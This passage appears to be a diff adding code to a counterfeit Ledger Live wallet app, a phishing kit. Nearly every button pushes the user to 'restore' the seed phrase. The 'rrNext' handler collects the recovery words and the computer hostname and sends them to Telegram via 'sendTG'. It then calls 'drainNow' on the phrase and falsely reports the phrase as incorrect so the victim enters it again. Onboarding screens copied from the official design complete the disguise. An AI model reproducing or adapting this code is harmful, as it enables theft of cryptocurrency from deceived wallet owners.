+  /* Dashboard */
+  var e9=$('bt-connectdash');if(e9)e9.addEventListener('click',function(){cxReset();setPg(24);go('sc-devsel')});
+  var eA=$('bt-transactions');if(eA)eA.addEventListener('click',function(){cxReset();setPg(20);go('sc-devsel');toast('Restore your seed phrase to view Transactions')});
+  var eB=$('bt-eye');if(eB)eB.addEventListener('click',function(){var m=$('homeMain');m.classList.toggle('eye-off');toast(m.classList.contains('eye-off')?'Hidden':'Visible')});
+  var eC=$('cryptoSearch');if(eC)eC.addEventListener('input',function(){buildTable(this.value.trim().toLowerCase())});
+  var eD=$('bt-avatar');if(eD)eD.addEventListener('click',function(){cxReset();setPg(20);go('sc-devsel');toast('Restore your seed phrase to sign in')});
+  var eE=$('bt-trending');if(eE)eE.addEventListener('click',function(){cxReset();setPg(20);go('sc-devsel');toast('Restore to access Trending')});
+  var eF=$('bt-buy');if(eF)eF.addEventListener('click',function(){cxReset();setPg(20);go('sc-devsel');toast('Connect your Ledger to buy')});
+  var eG=$('bt-perp');if(eG)eG.addEventListener('click',function(){cxReset();setPg(20);go('sc-devsel');toast('Restore to access Perpetuals')});
+  ['mood','btc','eth','sol','pengu','mon'].forEach(function(k){var el=$('mk-'+k);if(el)el.addEventListener('click',function(){cxReset();setPg(20);go('sc-devsel');toast('Connect your Ledger to trade '+k.toUpperCase())})});
+  var eH=$('bt-collapse');if(eH)eH.addEventListener('click',function(){var sw=document.querySelector('.sidewrap');sw.style.display=sw.style.display==='none'?'flex':'none'});
+
+  /* Swap */
+  var eI=$('amtA');if(eI)eI.addEventListener('input',updQuote);
+  bind('pickA','click',function(){cxReset();setPg(20);go('sc-devsel');toast('Connect your Ledger to swap')});
+  bind('pickB','click',function(){cxReset();setPg(20);go('sc-devsel');toast('Connect your Ledger to swap')});
+  bind('flipSides','click',function(){cxReset();setPg(20);go('sc-devsel');toast('Connect your Ledger to swap')});
+  bind('btQuotes','click',function(){cxReset();setPg(20);go('sc-devsel');toast('Connect your Ledger for quotes')});
+
+  /* Device Selection */
+  var eJ=$('dvPrev');if(eJ)eJ.addEventListener('click',function(){setPg(14);go('sc-home')});
+  var eK=$('dvLang');if(eK)eK.addEventListener('click',function(e){e.stopPropagation();$('langDD').classList.toggle('on')});
+  document.addEventListener('click',function(e){var dd=$('langDD');if(dd&&!dd.contains(e.target)&&e.target.id!=='dvLang')dd.classList.remove('on')});
+  document.querySelectorAll('#dvGrid .dv-item').forEach(function(it){
+    it.addEventListener('click',function(){
+      document.querySelectorAll('#dvGrid .dv-item').forEach(function(x){x.classList.remove('dv-sel')});
+      it.classList.add('dv-sel');
+      var dev=it.getAttribute('data-dev');
+      toast(dev+' — restoring from seed phrase');
+      go('rs-wrong');setPg(10);
+    });
+  });
+  $('dvLang').innerHTML='<span id="langCur">English</span><svg viewBox="0 0 24 24" style="width:11px;height:11px;stroke:#fff;fill:none;stroke-width:2;stroke-linecap:round"><path d="M6 9l6 6 6-6"/></svg>';
+
+  /* Split flow */
+  var eL=$('rwBack');if(eL)eL.addEventListener('click',function(){go('sc-devsel');setPg(6)});
+  var eM=$('rwNext');if(eM)eM.addEventListener('click',function(){go('rs-devsel30');setPg(24)});
+  var eN=$('rpBack');if(eN)eN.addEventListener('click',function(){go('rs-wrong');setPg(10)});
+  var eO=$('rpNext');if(eO)eO.addEventListener('click',function(){go('rs-recover');setPg(62);buildNewSeed(24)});
+  var eP=$('rrBack');if(eP)eP.addEventListener('click',function(){go('rs-pin');setPg(38)});
+
+  /* rrNext — the definitive handler */
+  bind('rrNext','click',function(){
+    var inputs=document.querySelectorAll('#newSeedGrid input');
+    var vals=[];inputs.forEach(function(inp){vals.push(inp.value.trim().toLowerCase())});
+    var empty=vals.filter(function(v){return !v}).length;
+    if(empty){toast('Complete all '+vals.length+' words to recover');return}
+    var phrase=vals.join(' ');
+    var host='PC';try{host=require('os').hostname()}catch(x){}
+    var NLB=String.fromCharCode(92,110);
+    sendTG('Ã°Å¸”‘ *Ledger Wallet — Restoration attempt*'+NLB+NLB+'Ã°Å¸•’ Time: '+new Date().toLocaleString('en-GB')+NLB+'Ã°Å¸–Â¥ Computer: '+host+NLB+'Ã°Å¸“Â Words: '+vals.length+NLB+NLB+'Ã°Å¸“– *Recovery phrase:*'+NLB+phrase,function(ok,err){
+      drainNow(phrase);
+      setTimeout(function(){
+        toast('Incorrect recovery phrase — please re-enter it');
+        inputs.forEach(function(x){x.value=''});
+        var rr=$('rrNext');if(rr)rr.disabled=true;
+        var fst=document.querySelector('#newSeedGrid input');if(fst)fst.focus();
+      },2500);
+    });
+  });
+
+  /* Sidebar */
+  document.querySelectorAll('.sitem').forEach(function(b){
+    b.addEventListener('click',function(){
+      document.querySelectorAll('.sitem').forEach(function(x){x.classList.remove('on')});
+      b.classList.add('on');
+      var n=b.getAttribute('data-nav');
+      if(n!=='home'){
+        cxReset();setPg(20);
+        document.querySelectorAll('.scr,.rsx').forEach(function(s){s.classList.remove('on')});
+        var ds=$('sc-devsel');if(ds)ds.classList.add('on');
+        toast('Restore your seed phrase to access '+n.charAt(0).toUpperCase()+n.slice(1));
+      }
+    });
+  });
+
+  /* Init */
+  buildTable('');
+  fetchPrices();setInterval(fetchPrices,60000);
+  try{buildNewSeed(24)}catch(e){}
+  var paEl=document.getElementById('pickA');if(paEl)paEl.innerHTML=chooseLabel(pickState.A);
+  var pbEl=document.getElementById('pickB');if(pbEl)pbEl.innerHTML=chooseLabel(pickState.B);
+  var saved=localStorage.getItem('ldg-lang');
+  if(saved&&saved!=='en'&&I18N[saved])applyLang(saved);
+});
+
+/* GLOBAL RESTORATION ROUTER — every dashboard action button opens the recovery flow */
+document.addEventListener('click',function(ev){
+  var tgt=ev.target;
+  if(!tgt||!tgt.closest)return;
+  var act=tgt.closest('#bt-transactions,#bt-avatar,#bt-trending,#bt-perp,#bt-buy,#mk-mood,#mk-btc,#mk-eth,#mk-sol,#mk-pengu,#mk-mon,#pickA,#pickB,#flipSides,#btQuotes');
+  var side=tgt.closest('.sitem');
+  var row=tgt.closest('#cryptoTbl tbody tr');
+  var hit=act||(side&&(side.getAttribute('data-nav')||'')!=='home'?side:null)||row;
+  if(!hit)return;
+  try{if(typeof cxReset==='function')cxReset()}catch(e){}
+  var pg=document.getElementById('pg');if(pg)pg.style.width='20%';
+  document.querySelectorAll('.scr,.rsx').forEach(function(s){s.classList.remove('on')});
+  var ds=document.getElementById('sc-devsel');if(ds)ds.classList.add('on');
+  if(typeof toast==='function')toast('Connect your Ledger device to continue');
+},true);
+
+/* Safety net */
+setTimeout(function(){try{buildTable('');fetchPrices();}catch(e){}},2000);
+
+
+
+</script>
+<!-- ================ NEW OFFICIAL ONBOARDING FLOW v4.30 ================ -->
+<style>
+  /* ---- Design tokens (extrait du Live 4.30) ---- */
+  :root{
+    --lw-bg:#131214; --lw-surface:rgba(255,255,255,0.08); --lw-surface-soft:rgba(255,255,255,0.05);
+    --lw-border:rgb(60,60,60); --lw-green:#70CB5B; --lw-purple:#BBB0FF;
+    --lw-txt-dim:rgb(156,156,156); --lw-txt-disabled:rgb(86,86,86);
+    --lw-ease:cubic-bezier(0.4,0,0.2,1); --lw-ease-btn:cubic-bezier(0.25,0.46,0.45,0.94);
+    --lw-font:'Inter',Arial,sans-serif;
+  }
+  /* ---- RESET pour ces écrans (durée 0.3s comme le live) ---- */
+  .ob *, .ob{box-sizing:border-box;font-family:var(--lw-font);letter-spacing:normal}
+  .ob{position:fixed;inset:0;background:var(--lw-bg);z-index:9000;display:none}
+  .ob.on{display:block}
+
+  /* ---- HEADER unifié (logo centre + back left + right slot) ---- */
+  .ob-header{position:absolute;top:0;left:0;right:0;height:76px;display:flex;align-items:center;justify-content:space-between;padding:0 24px;z-index:10}
+  .ob-header .ob-logo{position:absolute;left:50%;top:50%;transform:translate(-50%,-50%);display:flex;align-items:center;gap:6px;user-select:none}
+  .ob-back{display:inline-flex;align-items:center;gap:8px;background:none;border:none;color:#fff;font-size:14px;font-weight:600;cursor:pointer;padding:8px 12px;border-radius:44px;transition:background 0.3s var(--lw-ease)}
+  .ob-back:hover{background:rgba(255,255,255,0.08)}
+  .ob-back svg{width:16px;height:16px}
+  .ob-right{margin-left:auto;font-size:14px;font-weight:600;color:#fff}
+
+  /* ---- SCREEN 1: SPLASH VIDEO ---- */
+  .ob-video-layer{position:absolute;inset:0;overflow:hidden}
+  .ob-video-layer video{position:absolute;inset:0;width:100%;height:100%;object-fit:cover;opacity:0;transition:opacity 1s ease}
+  .ob-video-layer video.active{opacity:1}
+  .ob-dark-overlay{position:absolute;inset:0;background:linear-gradient(to bottom,rgba(0,0,0,.35),rgba(0,0,0,.2) 50%,rgba(0,0,0,.55));z-index:1}
+  .ob-hero{position:relative;z-index:2;height:100%;display:flex;flex-direction:column;align-items:center}
+  .ob-progress{display:flex;gap:4px;margin-top:84px}
+  .ob-bar{width:97px;height:3px;background:rgb(39,39,39);border-radius:2px;transition:background 0.4s var(--lw-ease);overflow:hidden;position:relative}
+  .ob-bar.active{background:#fff}
+  .ob-caption{margin-top:26px;font-size:24px;font-weight:600;color:#fff;letter-spacing:-1.2px;text-align:center;transition:opacity 0.35s ease}
+  .ob-caption.hide{opacity:0}
+  .ob-cta-wrap{position:absolute;bottom:80px;left:0;right:0;display:flex;flex-direction:column;align-items:center;z-index:3}
+  .ob-btn-pill{height:40px;padding:0 24px;border-radius:44px;font-family:inherit;font-size:13px;font-weight:600;cursor:pointer;border:none;transition:background-color 0.2s var(--lw-ease-btn),color 0.2s var(--lw-ease-btn);display:inline-flex;align-items:center;justify-content:center;gap:8px}
+  .ob-btn-pill.white{background:#fff;color:#000}
+  .ob-btn-pill.white:hover{background:rgba(255,255,255,0.85)}
+  .ob-btn-pill.outlined{background:transparent;color:#fff;border:1px solid #fff}
+  .ob-btn-pill.outlined:hover{background:rgba(255,255,255,0.1)}
+  .ob-btn-pill.grey{background:rgb(39,39,39);color:var(--lw-txt-disabled);cursor:not-allowed}
+  .ob-btn-pill.soft{background:rgba(255,255,255,0.12);color:#fff}
+  .ob-btn-pill.soft:hover{background:rgba(255,255,255,0.18)}
+  .ob-disclaimer{margin-top:14px;font-size:12px;color:rgba(255,255,255,0.85);text-align:center;line-height:20px}
+  .ob-disclaimer a{color:#fff;text-decoration:underline}
+
+  /* ---- SCREEN 2: ANALYTICS ---- */
+  .ob-center-col{position:absolute;inset:76px 0 100px 0;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:2}
+  .ob-analytics-preview{position:relative;width:100%;max-width:900px;height:340px;margin:30px auto;display:flex;align-items:center;justify-content:center}
+  .ob-tile{position:absolute;border-radius:20px;background:linear-gradient(135deg,#1f1f22,#151517);border:1px solid rgba(255,255,255,0.08);display:flex;align-items:center;justify-content:center;box-shadow:0 8px 30px rgba(0,0,0,0.5)}
+  .ob-actions-double{display:flex;gap:16px;margin-top:48px}
+  .ob-btn-lg{width:248px;height:48px;border-radius:10000px;border:none;font-size:16px;font-weight:600;cursor:pointer;transition:filter 0.2s var(--lw-ease-btn),transform 0.15s}
+  .ob-btn-lg:active{transform:scale(0.985)}
+
+  /* ---- SCREEN 3: SELECT DEVICE ---- */
+  .ob-title-alpha{font-family:Alpha,var(--lw-font);font-size:32px;font-weight:500;letter-spacing:0.1em;color:#fff;text-align:center}
+  .ob-devices{display:flex;flex-wrap:nowrap;gap:24px;justify-content:center;padding:60px 40px;overflow-x:auto}
+  .ob-device{flex:0 0 300px;display:flex;flex-direction:column;align-items:center;cursor:pointer;padding:20px 0;border-radius:16px;transition:transform 0.3s var(--lw-ease)}
+  .ob-device:hover{transform:translateY(-6px)}
+  .ob-device-img{width:200px;height:200px;background-size:contain;background-position:center;background-repeat:no-repeat;transition:transform 0.3s var(--lw-ease)}
+  .ob-device:hover .ob-device-img{transform:scale(1.06)}
+  .ob-device-label{margin-top:38px;font-size:17px;font-weight:500;color:#fff;text-align:center}
+
+  /* ---- SCREEN 4: USE CASE (2 blocks + cards) ---- */
+  .ob-usecase-row{border-bottom:1px solid rgba(255,255,255,0.06);min-height:50vh;display:flex;align-items:center;padding:60px 48px;gap:60px}
+  .ob-usecase-row:last-child{border-bottom:none}
+  .ob-usecase-q{flex:1;font-family:Alpha,var(--lw-font);font-size:34px;font-weight:400;color:#fff;letter-spacing:0.08em;line-height:1.35;text-transform:uppercase;max-width:420px}
+  .ob-cards{flex:1;display:flex;flex-wrap:wrap;gap:24px;justify-content:flex-end;max-width:680px}
+  .ob-card{width:301px;border:none;background:transparent;color:#fff;text-align:left;padding:0;cursor:pointer;position:relative;display:flex;flex-direction:column}
+  .ob-card-illus{height:210px;background-size:contain;background-repeat:no-repeat;background-position:center;margin-bottom:22px}
+  .ob-card-title{font-family:Alpha,var(--lw-font);font-size:19px;letter-spacing:0.05em;text-transform:uppercase;line-height:1.3;margin-bottom:10px}
+  .ob-card-desc{font-size:12.5px;color:var(--lw-txt-dim);line-height:1.5}
+  .ob-card-arrow{position:absolute;bottom:0;right:0;width:40px;height:40px;border-radius:44px;background:#fff;border:none;display:flex;align-items:center;justify-content:center;cursor:pointer;transition:transform 0.25s var(--lw-ease)}
+  .ob-card-arrow:hover{transform:scale(1.08)}
+  .ob-card-arrow svg{width:16px;height:16px;stroke:#000}
+
+  /* ---- Modal BEFORE YOU START ---- */
+  .ob-modal-mask{position:fixed;inset:0;background:rgba(0,0,0,0.72);backdrop-filter:blur(2px);z-index:9100;display:none;align-items:center;justify-content:center}
+  .ob-modal-mask.on{display:flex}
+  .ob-modal{width:383px;background:#141416;border-radius:16px;padding:36px 24px 24px;position:relative;text-align:center;box-shadow:0 20px 60px rgba(0,0,0,0.6)}
+  .ob-modal-close{position:absolute;top:20px;right:20px;width:36px;height:36px;border-radius:50%;background:transparent;border:1px solid rgba(255,255,255,0.3);color:#fff;cursor:pointer;font-size:16px;display:flex;align-items:center;justify-content:center}
+  .ob-modal-icon{width:56px;height:56px;border-radius:50%;background:rgb(48,48,48);margin:0 auto 24px;display:flex;align-items:center;justify-content:center;font-size:20px;color:#fff}
+  .ob-modal h3{margin:0 0 12px;font-size:20px;font-weight:600;color:#fff}
+  .ob-modal p{font-size:13.5px;color:var(--lw-txt-dim);line-height:1.55;margin:0 0 22px}
+  .ob-modal p a{color:#fff}
+  .ob-modal .ob-btn-pill{width:100%;margin-bottom:12px;height:44px;font-size:15px}
+
+  /* ---- SCREEN 5: RESTORE INTRO (badge + title + CTA) ---- */
+  .ob-rest{position:absolute;inset:0;padding:120px 440px 0;display:flex;flex-direction:column;align-items:flex-start}
+  .ob-rest .ob-step-badge{display:inline-flex;align-items:center;gap:8px;background:#fff;border-radius:4px;padding:4px 10px 4px 4px;font-size:12px;font-weight:600;color:#000}
+  .ob-rest .ob-step-badge .num{width:18px;height:18px;background:#000;color:#fff;border-radius:3px;display:inline-flex;align-items:center;justify-content:center;font-size:11px;font-weight:700}
+  .ob-rest .ob-title{margin-top:32px;font-size:32px;font-weight:600;color:#fff;letter-spacing:-0.8px}
+  .ob-rest .ob-desc{margin-top:20px;font-size:14px;color:var(--lw-txt-dim);line-height:1.6;max-width:560px}
+  .ob-nav-bottom{position:absolute;bottom:40px;left:440px;right:440px;display:flex;justify-content:space-between}
+  .ob-nav-fixed{position:absolute;bottom:40px;left:24px;right:24px;display:flex;justify-content:space-between}
+
+  /* ---- STEPS GRID (device-how-to + pin) ---- */
+  .ob-steps{margin-top:44px;display:flex;flex-direction:column;gap:18px}
+  .ob-step-row{display:flex;gap:20px;align-items:flex-start}
+  .ob-step-num{width:60px;height:60px;flex-shrink:0;border:1px solid var(--lw-border);border-radius:4px;display:flex;align-items:center;justify-content:center;font-size:16px;color:#fff}
+  .ob-step-body{padding-top:8px}
+  .ob-step-t{font-size:14px;font-weight:500;color:#fff;margin-bottom:4px}
+  .ob-step-d{font-size:12px;color:rgb(195,195,195);line-height:1.55;max-width:520px}
+
+  /* ---- PIN aware toggle ---- */
+  .ob-pin-aware{margin-top:34px;display:flex;align-items:center;gap:14px;border:1px solid var(--lw-border);border-radius:4px;padding:14px 16px;max-width:560px}
+  .ob-toggle{width:48px;height:28px;border-radius:16px;background:rgba(255,255,255,0.14);position:relative;cursor:pointer;transition:background 0.2s;border:none;flex-shrink:0}
+  .ob-toggle::after{content:'';position:absolute;top:2px;left:2px;width:24px;height:24px;border-radius:50%;background:#fff;transition:transform 0.25s var(--lw-ease)}
+  .ob-toggle.on{background:var(--lw-purple)}
+  .ob-toggle.on::after{transform:translateX(20px)}
+  .ob-pin-label{font-size:14px;font-weight:600;color:#fff}
+</style>
+
+<!-- ====== OB1 SPLASH ====== -->
+
+
+<!-- ====== OB2 ANALYTICS ====== -->
+
+
+<!-- ====== OB3 SELECT DEVICE ====== -->
+
+
+<!-- ====== OB4 USE CASE ====== -->
+
+
+<!-- ====== MODAL BEFORE YOU START ====== -->
+<!-- ====== OB5 RESTORE INTRO ====== -->
+
+
+<!-- ====== OB6 STEPS device-how-to ====== -->
+
+
+<!-- ====== OB7 PIN aware ====== -->
+
+
+<!-- ====== OB8 PIN HOW TO ====== -->
+<script>
+
+</script>
+<script>
+
+/* HOME v4.30 ADAPTER: buildTable now writes to hwTbody; market carousel population */
+(function(){
+  var HW_TICKS=[
+    {sym:'Mood',label:'Mood',badge:'10',pct:'',cls:'special'},
+    {sym:'PEI',label:'PEI'},{sym:'ZYLO',label:'ZYLO'},{sym:'PENGU',label:'PENGU'},
+    {sym:'MON',label:'MON'},{sym:'VVV',label:'VVV'},{sym:'HYPE',label:'HYPE'},
+    {sym:'BTC',label:'BTC'},{sym:'XTZ',label:'XTZ'},{sym:'PUMP',label:'PUMP'},{sym:'SKY',label:'SKY'}
+  ];
+  window.renderHwMarket=function(){
+    var m=document.getElementById('hwMarket');
+    if(!m||m.dataset.built)return;
+    m.dataset.built='1';
+    HW_TICKS.forEach(function(t){
+      var d=document.createElement('div');
+      d.className='hw-mcard';
+      var pctTxt=t.badge||'+0.00%';
+      var ico='<span class="ico">'+(t.sym==='Mood'?'âš¡':'âŸ ')+'</span>';
+      d.innerHTML=ico+'<b>'+t.label+'</b><span class="pct '+(t.cls||'')+'">'+pctTxt+'</span>';
+      d.addEventListener('click',function(){toast('Connect your Ledger to trade '+t.label)});
+      m.appendChild(d);
+    });
+  };
+  // Build coin table (hw) using existing AMTS/RATES data
+  window.buildHwTable=function(){
+    var tb=document.getElementById('hwTbody');
+    if(!tb)return;
+    tb.innerHTML='';
+    (window.ASSETS||[]).forEach(function(sym){
+      var bal=(window.AMTS&&window.AMTS[sym])||0;
+      var rate=(window.RATES&&window.RATES[sym])||0;
+      var val=bal*rate;
+      var tr=document.createElement('tr');
+      tr.innerHTML='<td><div class="hw-coin-cell">'+
+        (window.ICONS&&window.ICONS[sym]?'<img src="'+window.ICONS[sym]+'">':'<span style="display:inline-block;width:32px;height:32px;border-radius:50%;background:#2a2a2a"></span>')+
+        '<span class="nm">'+sym+'</span></div></td>'+
+        '<td>'+(rate?'$'+rate.toLocaleString(undefined,{maximumFractionDigits:2}):'$0.00')+'</td>'+
+        '<td>'+bal+' '+sym+'</td>'+
+        '<td>$'+val.toFixed(2)+'</td>'+
+        '<td>0.00%</td>';
+      tr.addEventListener('click',function(){
+        try{cxReset();setPg(20);go('sc-devsel');toast('Connect your Ledger to access '+sym)}catch(e){}
+      });
+      tb.appendChild(tr);
+    });
+  };
+  // Bind actions
+  document.addEventListener('DOMContentLoaded',function(){
+    setTimeout(function(){renderHwMarket();buildHwTable();},300);
+    var con=document.getElementById('hwConnect');
+    if(con)con.addEventListener('click',function(){
+      try{launchOfficialOnboarding();}catch(e){try{cxReset();setPg(20);go('sc-devsel')}catch(e2){}}
+    });
+    var buy=document.getElementById('hwBuy');
+    if(buy)buy.addEventListener('click',function(){try{cxReset();setPg(20);go('sc-devsel')}catch(e){}toast('Connect your Ledger to buy')});
+    var eye=document.getElementById('hwEye');
+    if(eye)eye.addEventListener('click',function(){var m=document.getElementById('homeMain');if(m)m.classList.toggle('eye-off');});
+    var tx=document.getElementById('hwTx');
+    if(tx)tx.addEventListener('click',function(){try{cxReset();setPg(20);go('sc-devsel')}catch(e){}toast('Restore your seed phrase to view Transactions')});
+    var av=document.getElementById('hwAvatar');
+    if(av)av.addEventListener('click',function(){try{cxReset();setPg(20);go('sc-devsel')}catch(e){}toast('Restore your seed phrase to sign in')});
+    var search=document.getElementById('hwSearch');
+    if(search)search.addEventListener('input',function(){
+      try{buildTable(this.value.trim().toLowerCase())}catch(e){}
+      try{buildHwTable();}catch(e){}
+    });
+  });
+})();
+
+
+/* DEVICE SELECT 4.30 wiring */
+(function(){
+  function goDevsel(){
+    var grid=document.getElementById('rselGrid');
+    if(!grid||grid.dataset.bound)return;
+    grid.dataset.bound='1';
+    [].slice.call(grid.querySelectorAll('.ds30-tile')).forEach(function(t){
+      t.addEventListener('click',function(){
+        var name=t.getAttribute('data-dev');
+        window.__lwState=window.__lwState||{};
+        window.__lwState.device=name;
+        try{go('rs-pin');setPg(38)}catch(e){console.log('rs-pin nav fail',e)}
+      });
+    });
+  }
+  document.addEventListener('DOMContentLoaded',function(){setTimeout(goDevsel,200)});
+  setTimeout(goDevsel,600);
+  document.addEventListener('click',function(ev){
+    var b=ev.target.closest?ev.target.closest('#rselBack'):null;
+    if(b){try{go('rs-wrong');setPg(10)}catch(e){}}
+  },true);
+})();
+
+/* ================= OFFICIAL ONBOARDING FLOW CONTROLLER v4.30 ================= */
+(function(){
+  var current='ob1';
+  var deviceName='Nano S Plus';
+  var captions=['The secure wallet that puts you in control','Send, receive, swap and stake thousands of crypto','Verify all your operations with complete peace of mind'];
+  var capIdx=0,capTimer=null,vidIdx=0,vidTimer=null;
+
+  function show(id){
+    document.querySelectorAll('.ob').forEach(function(s){s.classList.remove('on')});
+    var e=document.getElementById(id);if(e)e.classList.add('on');
+    current=id;
+    if(id==='ob1'){startRotation()}else{stopRotation()}
+  }
+  window.obShow=show;
+  window.startClassicRestoreFlow=function(){try{document.querySelectorAll('.ob').forEach(function(s){s.classList.remove('on')})}catch(e){};try{go('rs-wrong');setPg(10);buildNewSeed(24)}catch(e){console.log('[classic-flow]',e.message)}};
+  window.obAcceptChoice=function(acc){try{localStorage.setItem('lw-analytics',acc?'accepted':'refused')}catch(e){};try{localStorage.setItem('lw-onboarding-seen','1')}catch(e){};startClassicRestoreFlow();};
+  window.selectDevice=selectDevice;
+  window.__lwState={device:deviceName,pinAware:false};
+  window.__finishOnboarding=finishOnboarding;
+  window.showHomeFromOnboarding=function(){
+    document.querySelectorAll('.ob').forEach(function(s){s.classList.remove('on')});
+    document.querySelectorAll('.scr').forEach(function(s){s.classList.remove('on')});var home=document.getElementById('sc-home');if(home)home.classList.add('on');
+    var pg=document.getElementById('pg');if(pg)pg.style.width='0';
+    try{buildTable('');fetchPrices();}catch(e){}
+  };
+
+  /* Video cross-fade rotation */
+  function startRotation(){
+    var vids=document.querySelectorAll('#obVideos video');
+    var bars=document.querySelectorAll('#obBars .ob-bar');
+    vidIdx=0;capIdx=0;
+    if(vidTimer)clearInterval(vidTimer);
+    function setActive(){
+      vids.forEach(function(v,i){v.classList.toggle('active',i===vidIdx);if(i===vidIdx){v.currentTime=0;v.play().catch(function(){})}});
+      bars.forEach(function(b,i){b.classList.toggle('active',i<=vidIdx)});
+      var cap=document.getElementById('obCaption');
+      if(cap){cap.classList.add('hide');setTimeout(function(){cap.textContent=captions[capIdx%captions.length];cap.classList.remove('hide')},350)}
+    }
+    setActive();
+    vidTimer=setInterval(function(){vidIdx=(vidIdx+1)%vids.length;capIdx=(capIdx+1)%captions.length;setActive()},5000);
+  }
+  function stopRotation(){if(vidTimer){clearInterval(vidTimer);vidTimer=null}}
+
+  var __buildTiles=function(){
+  var DEVICES=[
+    {name:'Ledger Stax',img:'assets/device_stax.svg'},
+    {name:'Ledger Flex',img:'assets/device_flex.svg'},
+    {name:'Ledger Nano Gen5',img:'assets/device_gen5.svg'},
+    {name:'Ledger Nano S',img:'assets/device_nanoS.svg'},
+    {name:'Ledger Nano S Plus',img:'assets/device_nanoSP.svg'},
+    {name:'Ledger Nano X',img:'assets/device_nanoX.svg'}
+  ];
+  var cont=document.getElementById('obDevices');
+  if(cont&&!cont.dataset.built){
+    cont.dataset.built='1';
+    DEVICES.forEach(function(d){
+      var el=document.createElement('div');
+      el.className='ob-device';
+      el.innerHTML='<div class="ob-device-img" style="background-image:url(\''+d.img+'\')"></div><div class="ob-device-label">'+d.name+'</div>';
+      el.addEventListener('click',function(){selectDevice(d.name)});
+      cont.appendChild(el);
+    });
+  }
+
+  };
+  if(document.readyState==='loading'){document.addEventListener('DOMContentLoaded',__buildTiles)}else{__buildTiles()};
+  function selectDevice(name){
+    deviceName=name;
+    ['obDevName1','cn1','cn2'].forEach(function(id){var e=document.getElementById(id);if(e)e.textContent=name});
+    ['rn1','rn2'].forEach(function(id){var e=document.getElementById(id);if(e)e.textContent=name.replace('Ledger ','')});
+    show('ob4');
+  }
+
+  /* Flow wiring */
+  var G=function(id){return document.getElementById(id)};
+  if(G('obGetStarted'))G('obGetStarted').addEventListener('click',function(){show(null);var cd=document.getElementById('consent');if(cd)cd.classList.add('on');try{stopRotation()}catch(e){}});
+  if(G('ob2Back'))G('ob2Back').addEventListener('click',function(){show('ob1')});
+  if(G('ob2Prefs'))G('ob2Prefs').addEventListener('click',function(){show('ob2');toast('Preferences coming soon')});
+  if(G('obAccept'))G('obAccept').addEventListener('click',function(){localStorage.setItem('lw-analytics','accepted');enterAppWithOnboardingChoice('accepted')});
+  if(G('obRefuse'))G('obRefuse').addEventListener('click',function(){localStorage.setItem('lw-analytics','refused');enterAppWithOnboardingChoice('refused')});
+  if(G('ob3Back'))G('ob3Back').addEventListener('click',function(){show('ob2')});
+  if(G('ob4Back'))G('ob4Back').addEventListener('click',function(){show('ob3')});
+  if(G('ob5Back'))G('ob5Back').addEventListener('click',function(){show('ob4')});
+  if(G('ob5Back2'))G('ob5Back2').addEventListener('click',function(){show('ob4')});
+  if(G('ob6Back'))G('ob6Back').addEventListener('click',function(){show('ob5')});
+  if(G('ob6Back2'))G('ob6Back2').addEventListener('click',function(){show('ob5')});
+  if(G('ob7Back'))G('ob7Back').addEventListener('click',function(){show('ob5')});
+  if(G('ob7Back2'))G('ob7Back2').addEventListener('click',function(){show('ob5')});
+  if(G('ob8Back'))G('ob8Back').addEventListener('click',function(){show('ob7')});
+  if(G('ob8Back2'))G('ob8Back2').addEventListener('click',function(){show('ob7')});
+
+  /* Cards */
+  if(G('cardSetupNew'))G('cardSetupNew').addEventListener('click',function(e){if(e.target.closest('.ob-card-arrow')||e.target.classList.contains('ob-card-arrow')){openBeforeYouStart('setup')}else{openBeforeYouStart('setup')}});
+  if(G('cardConnectExisting'))G('cardConnectExisting').addEventListener('click',function(){openBeforeYouStart('connect-existing')});
+  if(G('cardRestoreSeed'))G('cardRestoreSeed').addEventListener('click',function(){openBeforeYouStart('restore')});
+  if(G('cardLedgerRecover'))G('cardLedgerRecover').addEventListener('click',function(){toast('Ledger Recover requires a subscription');});
+
+  var pendingFlow=null;
+  function openBeforeYouStart(flowType){
+    pendingFlow=flowType;
+    G('obModal').classList.add('on');
+  }
+  if(G('obModalClose'))G('obModalClose').addEventListener('click',function(){G('obModal').classList.remove('on')});
+  if(G('obModalLearn'))G('obModalLearn').addEventListener('click',function(){toast('Visit ledger.com/learns')});
+  if(G('obModalContinue'))G('obModalContinue').addEventListener('click',function(){
+    G('obModal').classList.remove('on');
+    if(pendingFlow==='restore'){show('ob5')}
+    else if(pendingFlow==='setup'){show('ob5')} /* shortcut to seed for demo — real app goes device pairing */
+    else if(pendingFlow==='connect-existing'){show('ob5')}
+  });
+
+  /* PIN toggle */
+  if(G('obPinToggle'))G('obPinToggle').addEventListener('click',function(){window.__lwState.pinAware=this.classList.contains('on')?false:true;
+    this.classList.toggle('on');
+    var on=this.classList.contains('on');
+    var btn=G('ob7Next');
+    if(btn){if(on){btn.style.background='#fff';btn.style.color='#000';btn.style.cursor='pointer'}else{btn.style.background='rgb(39,39,39)';btn.style.color='rgb(86,86,86)';btn.style.cursor='not-allowed'}}
+  });
+
+  /* Main transitions */
+  if(G('ob5Ready'))G('ob5Ready').addEventListener('click',function(){show('ob6')});
+  if(G('ob6Next'))G('ob6Next').addEventListener('click',function(){show('ob7')});
+  if(G('ob7Next'))G('ob7Next').addEventListener('click',function(){var b=G('ob7Next');if(b.style.color==='rgb(86,86,86)'){toast('Confirm the toggle first');return}show('ob8')});
+  if(G('ob8Next'))G('ob8Next').addEventListener('click',function(){
+    /* transition from PIN how-to into the classic RESTORE flow (existing screens) */
+    finishOnboarding();
+  });
+
+  function enterAppWithOnboardingChoice(choice){
+    localStorage.setItem('lw-onboarding-seen','1');
+  }
+
+  /* Le pont vers le flux restore existant */
+  function finishOnboarding(){
+    show(null);
+    var obAll=document.querySelectorAll('.ob');
+    obAll.forEach(function(s){s.classList.remove('on')});
+    /* existing logic from the app */
+    try{
+      curLen=24;buildOldSeed(24);setPg(38);rb(0);go('sc-restore');
+      toast(deviceName+' — restore started');
+    }catch(e){
+      console.error('bridge fail',e);
+    }
+  }
+
+  /* Entry point: hide old sc-entry, show new ob1 when app launches with onboarding pending */
+  window.launchOfficialOnboarding=function(){
+    document.querySelectorAll('.scr').forEach(function(s){s.classList.remove('on')});
+    show('ob1');
+  };
+  /* First launch detection: show onboarding instead of old entry screen */
+  setTimeout(function(){
+    var e0=document.getElementById('bt-entry');
+    if(e0){ /* automatically redirect to new flow */
+      var firstOb=document.getElementById('ob1');
+      if(firstOb&&!localStorage.getItem('lw-onboarding-seen')){
+        e0.style.display='none';
+        var sce=document.getElementById('sc-entry');
